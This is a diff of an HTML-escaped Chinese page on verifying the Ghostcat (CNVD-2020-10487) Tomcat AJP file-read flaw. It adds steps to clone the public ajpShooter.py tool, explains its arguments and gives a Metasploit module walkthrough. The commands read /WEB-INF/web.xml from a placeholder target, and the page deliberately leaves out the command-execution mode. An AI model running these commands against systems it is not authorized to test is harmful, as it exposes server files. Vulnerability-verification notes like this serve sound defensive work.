@@ -30,11 +30,28 @@
 &lt;/tbody&gt;
 &lt;/table&gt;
 &lt;p&gt;关键点：&lt;strong&gt;漏洞本质不是&amp;quot;文件读取&amp;quot;，而是&amp;quot;Tomcat 信任了直连 AJP 的人&amp;quot;&lt;/strong&gt;。如果 AJP 端口只对前置的 httpd 开放，这条链就不成立。&lt;/p&gt;
+&lt;h2 id="先拿到工具"&gt;先拿到工具
+&lt;/h2&gt;&lt;p&gt;&lt;code&gt;ajpShooter.py&lt;/code&gt; &lt;strong&gt;不是系统自带的，也不是 Burp/MSF 附带的&lt;/strong&gt;，得自己去仓库取：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;git clone https://github.com/00theway/Ghostcat-CNVD-2020-10487
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;cd&lt;/span&gt; Ghostcat-CNVD-2020-10487
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;python3 ajpShooter.py -h &lt;span class="c1"&gt;# 看参数，只用标准库，不需要 pip 装东西&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;仓库地址：&lt;a class="link" href="https://github.com/00theway/Ghostcat-CNVD-2020-10487" target="_blank" rel="noopener"
+&gt;github.com/00theway/Ghostcat-CNVD-2020-10487&lt;/a&gt;&lt;/p&gt;
 &lt;h2 id="最小验证请求"&gt;最小验证请求
-&lt;/h2&gt;&lt;p&gt;证明&amp;quot;存在&amp;quot;只需要读到应用内的文件，不需要往下走到命令执行：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;python ajpShooter.py http://target:8080 &lt;span class="m"&gt;8009&lt;/span&gt; /WEB-INF/web.xml read&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;判断依据：返回体里出现 &lt;code&gt;web-app&lt;/code&gt;、&lt;code&gt;servlet-mapping&lt;/code&gt; 这类 XML 结构，说明文件确实被读出来了。读到文件就已经成立，往后能做什么不在本文范围。&lt;/p&gt;
-&lt;p&gt;用 curl 打 8009 不会有正常响应——AJP 不是 HTTP 协议，硬发 HTTP 只会拿到空包或连接被关，&lt;strong&gt;别拿这个结果当&amp;quot;不存在&amp;quot;&lt;/strong&gt;。&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;证明&amp;quot;存在&amp;quot;只需要读到应用内的文件，不需要往下走到命令执行（工具的 &lt;code&gt;read&lt;/code&gt; 模式就是干这个）：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;python3 ajpShooter.py http://target:8080 &lt;span class="m"&gt;8009&lt;/span&gt; /WEB-INF/web.xml read&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;四个位置参数依次是：&lt;strong&gt;站点 URL（带 http:// 和端口，多应用部署时带上 context path，如 &lt;code&gt;http://target:8080/demo/&lt;/code&gt;）&lt;/strong&gt;、&lt;strong&gt;AJP 端口&lt;/strong&gt;、&lt;strong&gt;要读的文件路径&lt;/strong&gt;、&lt;strong&gt;&lt;code&gt;read&lt;/code&gt; 模式&lt;/strong&gt;。AJP 不在目标 IP 上时用 &lt;code&gt;--ajp-ip&lt;/code&gt; 单独指定。&lt;/p&gt;
+&lt;p&gt;判断依据：返回体里出现 &lt;code&gt;web-app&lt;/code&gt;、&lt;code&gt;servlet-mapping&lt;/code&gt; 这类 XML 结构，说明文件确实被读出来了。读到文件就已经成立，&lt;code&gt;eval&lt;/code&gt; 模式（把文件当 JSP 执行）不在本文范围，也不要在这里试。&lt;/p&gt;
+&lt;h2 id="只有-metasploit-时"&gt;只有 Metasploit 时
+&lt;/h2&gt;&lt;p&gt;MSF 自带同名模块，不用 clone 脚本：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;msfconsole
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;use auxiliary/admin/http/tomcat/ghostcat
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;show actions &lt;span class="c1"&gt;# 选择读取动作&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;set&lt;/span&gt; RHOSTS target
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;set&lt;/span&gt; RPORT &lt;span class="m"&gt;8080&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;run&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;模块的具体选项用 &lt;code&gt;show options&lt;/code&gt; 看，AJP 端口和要读的文件各是一个单独参数。读取结果同样以能否看到 &lt;code&gt;WEB-INF&lt;/code&gt; 下的 XML 结构为准。&lt;/p&gt;
+&lt;p&gt;用 curl 打 8009 不会有正常响应——AJP 不是 HTTP 协议，硬发 HTTP 只会拿到空包或连接被关，&lt;strong&gt;别拿这个结果当&amp;quot;不存在&amp;quot;&lt;/strong&gt;。想先确认端口是不是 AJP，用 &lt;code&gt;nc -vz target 8009&lt;/code&gt; 确认可达即可，协议判别交给上面两个工具。&lt;/p&gt;
 &lt;h2 id="复现步骤"&gt;复现步骤
 &lt;/h2&gt;&lt;ol&gt;
 &lt;li&gt;确认 8009 从外部可达：&lt;code&gt;nc -vz target 8009&lt;/code&gt;；能连通且返回不是立即 RST。&lt;/li&gt;
